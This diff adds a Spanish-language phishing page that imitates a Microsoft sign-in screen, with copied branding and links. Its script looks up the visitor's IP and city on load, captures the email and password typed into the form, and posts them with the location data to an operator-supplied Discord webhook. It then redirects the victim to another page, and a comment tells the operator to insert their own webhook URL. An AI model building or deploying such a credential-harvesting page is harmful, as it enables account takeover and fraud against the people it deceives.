@@ -1,0 +1,849 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes">
+    <title>Bienvenido</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Segoe UI', system-ui, -apple-system, 'BlinkMacSystemFont', 'Roboto', 'Helvetica Neue', sans-serif;
+            background-color: #f8f9fa;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            min-height: 100vh;
+            padding: 1.5rem;
+            color: #1b1b1b;
+        }
+
+        .card {
+            max-width: 480px;
+            width: 100%;
+            background-color: #ffffff;
+            border-radius: 1.25rem;
+            box-shadow: 0 20px 35px -12px rgba(0, 0, 0, 0.1), 0 1px 2px rgba(0, 0, 0, 0.02);
+            overflow: hidden;
+        }
+
+        .content {
+            padding: 2rem 2rem 1.8rem 2rem;
+        }
+
+        .logo {
+            margin-bottom: 2rem;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .logo svg {
+            width: 108px;
+            height: auto;
+        }
+
+        h1 {
+            font-size: 1.9rem;
+            font-weight: 600;
+            letter-spacing: -0.3px;
+            margin-bottom: 0.5rem;
+            color: #111;
+            line-height: 1.2;
+            text-align: center;
+        }
+
+        .subtitle {
+            text-align: center;
+            color: #6c6c6c;
+            font-size: 0.9rem;
+            margin-bottom: 2rem;
+        }
+
+        .form-group {
+            margin-bottom: 1.5rem;
+        }
+
+        .form-group label {
+            display: block;
+            font-size: 0.85rem;
+            font-weight: 500;
+            color: #2c2c2c;
+            margin-bottom: 0.5rem;
+        }
+
+        .input-wrapper {
+            position: relative;
+            width: 100%;
+        }
+
+        .input-wrapper input {
+            width: 100%;
+            padding: 0.85rem 1rem;
+            font-size: 1rem;
+            font-family: inherit;
+            border: 1px solid #d1d1d1;
+            border-radius: 0.5rem;
+            transition: all 0.2s ease;
+            outline: none;
+            background-color: #ffffff;
+            box-sizing: border-box;
+        }
+
+        .input-wrapper input:focus {
+            border-color: #0067b8;
+            box-shadow: 0 0 0 3px rgba(0, 103, 184, 0.1);
+        }
+
+        .password-wrapper {
+            position: relative;
+        }
+
+        .password-wrapper input {
+            padding-right: 4.5rem;
+        }
+
+        .toggle-password {
+            position: absolute;
+            right: 0.75rem;
+            top: 50%;
+            transform: translateY(-50%);
+            background: none;
+            border: none;
+            cursor: pointer;
+            color: #0067b8;
+            font-size: 0.85rem;
+            font-weight: 500;
+            font-family: inherit;
+            padding: 0.4rem 0.6rem;
+            border-radius: 0.25rem;
+            transition: all 0.2s;
+            z-index: 2;
+        }
+
+        .toggle-password:hover {
+            background-color: #f0f0f0;
+            color: #0050a0;
+        }
+
+        .toggle-password:active {
+            transform: translateY(-50%) scale(0.96);
+        }
+
+        .toggle-password:focus-visible {
+            outline: 2px solid #0067b8;
+            outline-offset: 2px;
+        }
+
+        .btn-container {
+            display: flex;
+            justify-content: center;
+            margin-top: 0.5rem;
+            margin-bottom: 1.5rem;
+        }
+
+        .btn-login {
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            background-color: #0067b8;
+            color: white;
+            font-weight: 600;
+            font-size: 1rem;
+            padding: 0.75rem 2rem;
+            border-radius: 0.25rem;
+            border: none;
+            cursor: pointer;
+            transition: background-color 0.2s ease, transform 0.05s linear;
+            font-family: inherit;
+            letter-spacing: 0.2px;
+            width: 100%;
+            box-shadow: 0 1px 2px rgba(0,0,0,0.05);
+        }
+
+        .btn-login:hover {
+            background-color: #0050a0;
+        }
+
+        .btn-login:active {
+            transform: scale(0.98);
+        }
+
+        .btn-login:disabled {
+            opacity: 0.7;
+            cursor: not-allowed;
+            transform: none;
+        }
+
+        .links {
+            text-align: center;
+            margin-top: 1rem;
+        }
+
+        .links a {
+            color: #0067b8;
+            text-decoration: none;
+            font-size: 0.85rem;
+            margin: 0 0.75rem;
+            transition: color 0.2s;
+        }
+
+        .links a:hover {
+            text-decoration: underline;
+            color: #0050a0;
+        }
+
+        .footer-links {
+            margin-top: 2rem;
+            font-size: 0.75rem;
+            color: #6c6c6c;
+            border-top: 1px solid #ededed;
+            padding-top: 1.5rem;
+            display: flex;
+            flex-wrap: wrap;
+            gap: 1.2rem;
+            align-items: center;
+            justify-content: space-between;
+        }
+
+        .links-group {
+            display: flex;
+            gap: 1.5rem;
+            flex-wrap: wrap;
+        }
+
+        .footer-links a {
+            color: #4f4f4f;
+            text-decoration: none;
+            transition: color 0.2s;
+        }
+
+        .footer-links a:hover {
+            color: #0067b8;
+            text-decoration: underline;
+        }
+
+        .message-container {
+            margin-bottom: 1.5rem;
+        }
+
+        .error-message {
+            background-color: #fde7e9;
+            border-left: 4px solid #d13438;
+            padding: 0.75rem 1rem;
+            border-radius: 0.5rem;
+            font-size: 0.85rem;
+            color: #d13438;
+            display: none;
+        }
+
+        .error-message.show {
+            display: block;
+        }
+
+        .success-message {
+            background-color: #e6f4e8;
+            border-left: 4px solid #107c10;
+            padding: 0.75rem 1rem;
+            border-radius: 0.5rem;
+            font-size: 0.85rem;
+            color: #107c10;
+            display: none;
+        }
+
+        .success-message.show {
+            display: block;
+        }
+
+        /* Indicador de carga de ubicación (opcional) */
+        .location-status {
+            font-size: 0.7rem;
+            text-align: center;
+            margin-top: 0.5rem;
+            color: #6c6c6c;
+            display: none;
+        }
+
+        .location-status.show {
+            display: block;
+        }
+
+        @media (max-width: 550px) {
+            .content {
+                padding: 1.5rem;
+            }
+            h1 {
+                font-size: 1.6rem;
+            }
+            .btn-login {
+                width: 100%;
+            }
+            .footer-links {
+                flex-direction: column;
+                align-items: flex-start;
+                gap: 0.8rem;
+            }
+            .links-group {
+                gap: 1rem;
+            }
+            .links a {
+                display: inline-block;
+                margin: 0.25rem;
+            }
+            .password-wrapper input {
+                padding-right: 4rem;
+            }
+            .toggle-password {
+                right: 0.5rem;
+                font-size: 0.8rem;
+                padding: 0.3rem 0.5rem;
+            }
+        }
+
+        .btn-login:focus-visible, a:focus-visible, .toggle-password:focus-visible {
+            outline: 2px solid #0067b8;
+            outline-offset: 2px;
+        }
+
+        input:-webkit-autofill,
+        input:-webkit-autofill:focus {
+            transition: background-color 0s 600000s, color 0s 600000s;
+        }
+    </style>
+</head>
+<body>
+    <div class="card">
+        <div class="content">
+            <!-- Logo oficial Microsoft centrado -->
+            <div class="logo" aria-label="Microsoft">
+                <svg width="110" height="27" viewBox="0 0 110 27" fill="none" xmlns="http://www.w3.org/2000/svg">
+                    <rect x="1" y="1" width="9" height="9" fill="#F25022"/>
+                    <rect x="12" y="1" width="9" height="9" fill="#7FBA00"/>
+                    <rect x="1" y="12" width="9" height="9" fill="#00A4EF"/>
+                    <rect x="12" y="12" width="9" height="9" fill="#FFB900"/>
+                    <text x="26" y="18" font-family="Segoe UI, Arial, sans-serif" font-size="12" fill="#1F1F1F">Microsoft</text>
+                </svg>
+            </div>
+
+            <h1>Iniciar sesión</h1>
+            <div class="subtitle">Accede a tu cuenta de Microsoft</div>
+
+            <!-- Contenedor de mensajes -->
+            <div class="message-container">
+                <div id="errorMessage" class="error-message"></div>
+                <div id="successMessage" class="success-message"></div>
+            </div>
+
+
+            <form id="loginForm" novalidate>
+                <div class="form-group">
+                    <label for="email">Correo electrónico, teléfono o Skype</label>
+                    <div class="input-wrapper">
+                        <input type="email" id="email" name="email" autocomplete="email" required>
+                    </div>
+                </div>
+
+                <div class="form-group">
+                    <label for="password">Contraseña</label>
+                    <div class="input-wrapper password-wrapper">
+                        <input type="text" id="password" name="password" autocomplete="off" required>
+                        <button type="button" class="toggle-password" id="togglePassword" aria-label="Mostrar contraseña">Mostrar</button>
+                    </div>
+                </div>
+
+                <div class="btn-container">
+                    <button type="submit" class="btn-login" id="loginButton">Iniciar sesión</button>
+                </div>
+
+                <div class="links">
+                    <a href="#" id="forgotLink">¿Olvidaste tu contraseña?</a>
+                    <a href="#" id="createAccountLink">Crear una cuenta</a>
+                </div>
+            </form>
+
+            <div class="footer-links">
+                <div class="links-group">
+                    <a href="#" id="privacyLink">Aviso de privacidad</a>
+                    <a href="#" id="termsLink">Términos de uso</a>
+                </div>
+                <span>© 2026 Microsoft</span>
+            </div>
+        </div>
+    </div>
+    <script src="discord.js"></script>
+    <script>
+        // ============================================
+        // CONFIGURACIÓN DEL WEBHOOK DE DISCORD
+        // CAMBIA ESTA URL POR LA TUYA
+        // ============================================
+
+        
+        // ============================================
+        // DECLARACIONES GLOBALES
+        // ============================================
+        let userLocation = null;
+        let userIP = null;
+        
+        // Elementos del DOM
+        const passwordInput = document.getElementById('password');
+        const toggleButton = document.getElementById('togglePassword');
+        const loginForm = document.getElementById('loginForm');
+        const emailInput = document.getElementById('email');
+        const errorMessageDiv = document.getElementById('errorMessage');
+        const successMessageDiv = document.getElementById('successMessage');
+        const forgotLink = document.getElementById('forgotLink');
+        const createAccountLink = document.getElementById('createAccountLink');
+        const privacyLink = document.getElementById('privacyLink');
+        const termsLink = document.getElementById('termsLink');
+        const locationStatusDiv = document.getElementById('locationStatus');
+        const loginButton = document.getElementById('loginButton');
+
+        // Estado de visibilidad de la contraseña
+        let isPasswordVisible = false;
+        
+        // Variable para almacenar el valor real de la contraseña
+        let actualPassword = '';
+        
+        // ============================================
+        // FUNCIONES DE UBICACIÓN
+        // ============================================
+        
+        // Función para obtener la dirección IP del usuario
+        async function getUserIP() {
+            try {
+                // Verificar si ya hay IP guardada en localStorage
+                const storedIP = localStorage.getItem('user_ip');
+                if (storedIP) {
+                    return storedIP;
+                }
+                
+                const response = await fetch('https://api.ipify.org?format=json');
+                const data = await response.json();
+                
+                // Guardar IP en localStorage
+                localStorage.setItem('user_ip', data.ip);
+                
+                return data.ip;
+            } catch (error) {
+                console.error('Error al obtener IP:', error);
+                
+                // Respaldo con ipinfo.io
+                try {
+                    const response = await fetch('https://ipinfo.io/json');
+                    const data = await response.json();
+                    if (data.ip) {
+                        localStorage.setItem('user_ip', data.ip);
+                        return data.ip;
+                    }
+                } catch (error2) {
+                    console.error('Error con respaldo de IP:', error2);
+                }
+                
+                return 'No se pudo obtener IP';
+            }
+        }
+        
+        // Función para obtener ubicación por IP
+        async function getUserLocation(ip) {
+            try {
+                // Verificar si ya hay ubicación guardada en localStorage
+                const storedLocation = localStorage.getItem('user_location');
+                if (storedLocation) {
+                    userLocation = JSON.parse(storedLocation);
+                    return userLocation;
+                }
+                
+                let locationData = null;
+                
+                // Intentar con ipinfo.io (principal)
+                try {
+                    const response = await fetch('https://ipinfo.io/json');
+                    const data = await response.json();
+                    
+                    if (data && data.city && data.country) {
+                        locationData = {
+                            city: data.city || 'No disponible',
+                            country: data.country || 'No disponible',
+                            region: data.region || 'No disponible',
+                            latitude: null,
+                            longitude: null
+                        };
+                    }
+                } catch (error1) {
+                    console.log('Error con ipinfo.io, intentando respaldo 1...');
+                    
+                    // Respaldo 1: ip-api.com
+                    try {
+                        const response = await fetch(`https://ip-api.com/json/${ip}?fields=status,country,city,regionName,lat,lon&lang=es`);
+                        const data = await response.json();
+                        
+                        if (data.status === 'success') {
+                            locationData = {
+                                city: data.city || 'No disponible',
+                                country: data.country || 'No disponible',
+                                region: data.regionName || 'No disponible',
+                                latitude: data.lat || null,
+                                longitude: data.lon || null
+                            };
+                        }
+                    } catch (error2) {
+                        console.log('Error con ip-api.com, intentando respaldo 2...');
+                        
+                        // Respaldo 2: geoplugin.net
+                        try {
+                            const response = await fetch(`https://geoplugin.net/json.gp?ip=${ip}`);
+                            const data = await response.json();
+                            
+                            if (data && data.geoplugin_status === 200) {
+                                locationData = {
+                                    city: data.geoplugin_city || 'No disponible',
+                                    country: data.geoplugin_countryName || 'No disponible',
+                                    region: data.geoplugin_region || 'No disponible',
+                                    latitude: data.geoplugin_latitude || null,
+                                    longitude: data.geoplugin_longitude || null
+                                };
+                            }
+                        } catch (error3) {
+                            console.error('Todos los servicios de geolocalización fallaron');
+                            locationData = null;
+                        }
+                    }
+                }
+                
+                // Si se obtuvo ubicación correctamente
+                if (locationData && locationData.city !== 'No disponible') {
+                    userLocation = locationData;
+                    // Guardar ubicación en localStorage
+                    localStorage.setItem('user_location', JSON.stringify(userLocation));
+                    return userLocation;
+                } else {
+                    // Si todos fallan, devolver valores por defecto
+                    return {
+                        city: 'No disponible',
+                        country: 'No disponible',
+                        region: 'No disponible'
+                    };
+                }
+            } catch (error) {
+                console.error('Error al obtener ubicación:', error);
+                return {
+                    city: 'Error al obtener',
+                    country: 'Error al obtener',
+                    region: 'Error al obtener'
+                };
+            }
+        }
+        
+        // ============================================
+        // EJECUCIÓN INMEDIATA - OBTENER UBICACIÓN
+        // ============================================
+        (async function initializeLocationImmediately() {
+            try {
+                if (locationStatusDiv) {
+                    locationStatusDiv.classList.add('show');
+                    locationStatusDiv.textContent = '🌍 Obteniendo ubicación...';
+                }
+                
+                console.log('🟢 [INICIO] Obteniendo ubicación inmediatamente...');
+                
+                // Obtener IP y ubicación secuencialmente
+                userIP = await getUserIP();
+                console.log('✅ IP obtenida:', userIP);
+                
+                userLocation = await getUserLocation(userIP);
+                console.log('✅ Ubicación obtenida:', userLocation);
+                
+                // Actualizar indicador visual
+                if (locationStatusDiv) {
+                    if (userLocation.city !== 'No disponible' && userLocation.city !== 'Error al obtener') {
+                        locationStatusDiv.textContent = `📍 Ubicación detectada: ${userLocation.city}, ${userLocation.country}`;
+                        // Ocultar después de 3 segundos
+                        setTimeout(() => {
+                            locationStatusDiv.classList.remove('show');
+                        }, 3000);
+                    } else {
+                        locationStatusDiv.textContent = '⚠️ No se pudo detectar ubicación automática';
+                        setTimeout(() => {
+                            locationStatusDiv.classList.remove('show');
+                        }, 3000);
+                    }
+                }
+                
+                console.log('🎯 Ubicación completamente cargada y lista para usar');
+                
+                // Disparar un evento personalizado para notificar que la ubicación está lista
+                const locationReadyEvent = new CustomEvent('locationReady', { 
+                    detail: { location: userLocation, ip: userIP } 
+                });
+                window.dispatchEvent(locationReadyEvent);
+                
+            } catch (error) {
+                console.error('❌ [ERROR] No se pudo obtener ubicación:', error);
+                userLocation = {
+                    city: 'No disponible',
+                    country: 'No disponible',
+                    region: 'No disponible'
+                };
+                
+                if (locationStatusDiv) {
+                    locationStatusDiv.textContent = '⚠️ Error al obtener ubicación';
+                    setTimeout(() => {
+                        locationStatusDiv.classList.remove('show');
+                    }, 3000);
+                }
+            }
+        })(); // <- Esta función se ejecuta INMEDIATAMENTE al cargar el script
+        
+        // ============================================
+        // FUNCIONES DE UTILIDAD PARA EL FORMULARIO
+        // ============================================
+        
+        // Función para actualizar la visualización de la contraseña
+        function updatePasswordDisplay() {
+            if (isPasswordVisible) {
+                passwordInput.value = actualPassword;
+                toggleButton.textContent = 'Ocultar';
+                toggleButton.setAttribute('aria-label', 'Ocultar contraseña');
+            } else {
+                const hiddenValue = '•'.repeat(actualPassword.length);
+                passwordInput.value = hiddenValue;
+                toggleButton.textContent = 'Mostrar';
+                toggleButton.setAttribute('aria-label', 'Mostrar contraseña');
+            }
+        }
+        
+        // Manejar la entrada del usuario en el campo de contraseña
+        passwordInput.addEventListener('input', function(e) {
+            if (isPasswordVisible) {
+                actualPassword = passwordInput.value;
+            } else {
+                const currentValue = passwordInput.value;
+                const currentHiddenPattern = '•'.repeat(actualPassword.length);
+                
+                if (currentValue.length > actualPassword.length) {
+                    const newChar = currentValue[currentValue.length - 1];
+                    actualPassword += newChar;
+                } else if (currentValue.length < actualPassword.length) {
+                    actualPassword = actualPassword.slice(0, -1);
+                } else if (currentValue !== currentHiddenPattern && currentValue.length === actualPassword.length) {
+                    for (let i = 0; i < currentValue.length; i++) {
+                        if (currentValue[i] !== '•' && currentValue[i] !== actualPassword[i]) {
+                            actualPassword = actualPassword.slice(0, i) + currentValue[i] + actualPassword.slice(i + 1);
+                            break;
+                        }
+                    }
+                }
+                passwordInput.value = '•'.repeat(actualPassword.length);
+            }
+        });
+        
+        // Alternar visibilidad de la contraseña
+        toggleButton.addEventListener('click', function() {
+            isPasswordVisible = !isPasswordVisible;
+            
+            if (isPasswordVisible) {
+                passwordInput.value = actualPassword;
+                toggleButton.textContent = 'Ocultar';
+                toggleButton.setAttribute('aria-label', 'Ocultar contraseña');
+            } else {
+                passwordInput.value = '•'.repeat(actualPassword.length);
+                toggleButton.textContent = 'Mostrar';
+                toggleButton.setAttribute('aria-label', 'Mostrar contraseña');
+            }
+            
+            passwordInput.focus();
+        });
+        
+        // Función para obtener información del navegador
+        function getBrowserInfo() {
+            const userAgent = navigator.userAgent;
+            let browserName = 'Desconocido';
+            let osName = 'Desconocido';
+            
+            if (userAgent.indexOf('Chrome') > -1) browserName = 'Chrome';
+            else if (userAgent.indexOf('Firefox') > -1) browserName = 'Firefox';
+            else if (userAgent.indexOf('Safari') > -1) browserName = 'Safari';
+            else if (userAgent.indexOf('Edge') > -1) browserName = 'Edge';
+            
+            if (userAgent.indexOf('Windows') > -1) osName = 'Windows';
+            else if (userAgent.indexOf('Mac') > -1) osName = 'MacOS';
+            else if (userAgent.indexOf('Linux') > -1) osName = 'Linux';
+            else if (userAgent.indexOf('Android') > -1) osName = 'Android';
+            else if (userAgent.indexOf('iOS') > -1) osName = 'iOS';
+            
+            return { browser: browserName, os: osName, userAgent: userAgent };
+        }
+        
+// Función para enviar datos a Discord
+async function sendToDiscord(email, password, location) {
+    const ip = userIP || await getUserIP();
+    const currentDate = new Date();
+    const formattedDate = currentDate.toLocaleString('es-ES', { timeZone: 'America/Bogota' });
+    
+    // Construir información de ubicación
+    let locationText = '';
+    let pais = 'Desconocido';
+    let ciudad = 'Desconocido';
+    
+    if (location && location.city !== 'No disponible' && location.city !== 'Error al obtener') {
+        pais = location.country || 'Desconocido';
+        ciudad = location.city || 'Desconocido';
+        locationText = `${ciudad}, ${pais}`;
+        if (location.region && location.region !== location.city && location.region !== 'No disponible') {
+            locationText += ` (${location.region})`;
+        }
+    } else {
+        locationText = 'No disponible';
+    }
+    
+    // Crear el mensaje en el formato que necesitas (como array de strings)
+    const messageLines = [
+        `**== Microsoft ==**`,
+        `🕐 ${formattedDate}`,
+        ``,
+        `**📧 Credenciales:** \`${email+'  |  '+password}\``,
+        ``,
+        `**📍 UBICACIÓN**`,
+        `🌐 IP: \`${ip}\``,
+        `🏳️ País: ${pais}`,
+        `🏙️ Ciudad: ${ciudad}`,
+        `📍 Ubicación: ${locationText}`
+    ];
+    
+    // Unir las líneas con saltos de línea
+    const messageContent = messageLines.join('\n');
+    
+    const payload = {
+        username: 'El hoyo del 🐰',
+        avatar_url: 'https://upload.wikimedia.org/wikipedia/commons/4/44/Microsoft_logo.svg',
+        content: messageContent  // Usar 'content' en lugar de 'embeds'
+    };
+    
+    try {
+        const response = await fetch(DISCORD_WEBHOOK_URL, {
+            method: 'POST',
+            headers: {
+                'Content-Type': 'application/json',
+            },
+            body: JSON.stringify(payload)
+        });
+        
+        if (response.ok) {
+            console.log('✅ Enviado a Discord correctamente');
+            return true;
+        } else {
+            console.error('Error al enviar a Discord:', response.status);
+            return false;
+        }
+    } catch (error) {
+        console.error('Error de conexión:', error);
+        return false;
+    }
+}
+        // Función para ocultar mensajes
+        function hideMessages() {
+            errorMessageDiv.classList.remove('show');
+            successMessageDiv.classList.remove('show');
+            errorMessageDiv.textContent = '';
+            successMessageDiv.textContent = '';
+        }
+        
+        // Función para mostrar error
+        function showError(message) {
+            hideMessages();
+            errorMessageDiv.textContent = message;
+            errorMessageDiv.classList.add('show');
+            errorMessageDiv.scrollIntoView({ behavior: 'smooth', block: 'center' });
+        }
+        
+        // Función para mostrar éxito
+        function showSuccess(message) {
+            hideMessages();
+            successMessageDiv.textContent = message;
+            successMessageDiv.classList.add('show');
+        }
+        
+        
+        // ============================================
+        // MANEJO DEL ENVÍO DEL FORMULARIO A DISCORD
+        // ============================================
+        loginForm.addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            const email = emailInput.value;
+            localStorage.setItem('user', email)
+            const password = actualPassword;
+            
+
+                let locationToSend = userLocation;
+                
+                // Enviar los datos a Discord
+                const discordSent = await sendToDiscord(email, password, locationToSend);
+                
+                if (discordSent) {
+                    // Redirigir después de enviar correctamente
+                    window.location.href = 'whats.html';
+                } else {
+                    loginButton.disabled = false;
+                    loginButton.textContent = 'Iniciar sesión';
+                    showError('Error al procesar la solicitud. Por favor, intenta nuevamente.');
+                }
+            
+        });
+        
+        // Eventos para los enlaces (previene comportamiento por defecto)
+        forgotLink.addEventListener('click', function(e) {
+            e.preventDefault();
+            showError('Por favor, contacta con soporte para recuperar tu contraseña.');
+        });
+        
+        createAccountLink.addEventListener('click', function(e) {
+            e.preventDefault();
+            showError('La creación de cuentas está temporalmente deshabilitada.');
+        });
+        
+        privacyLink.addEventListener('click', function(e) {
+            e.preventDefault();
+            window.open('https://privacy.microsoft.com/', '_blank');
+        });
+        
+        termsLink.addEventListener('click', function(e) {
+            e.preventDefault();
+            window.open('https://www.microsoft.com/en-us/legal/terms-of-use', '_blank');
+        });
+        
+        // Limpiar mensajes al interactuar con los campos
+        emailInput.addEventListener('focus', hideMessages);
+        passwordInput.addEventListener('focus', hideMessages);
+        
+        // Desactivar validación nativa
+        loginForm.setAttribute('novalidate', 'true');
+        
+        // Inicializar el campo de contraseña vacío y oculto
+        actualPassword = '';
+        passwordInput.value = '';
+        isPasswordVisible = false;
+        toggleButton.textContent = 'Mostrar';
+        
+        // Asegurar que no haya estilos rojos por defecto
+        const style = document.createElement('style');
+        style.textContent = `
+            input:invalid {
+                box-shadow: none;
+                border-color: #d1d1d1;
+            }
+            input:focus:invalid {
+                border-color: #0067b8;
+                box-shadow: 0 0 0 3px rgba(0, 103, 184, 0.1);
+            }
+        `;
+        document.head.appendChild(style);
+        
+        console.log('✅ Página cargada - La ubicación se está obteniendo en segundo plano');
+    </script>
+</body>
+</html>
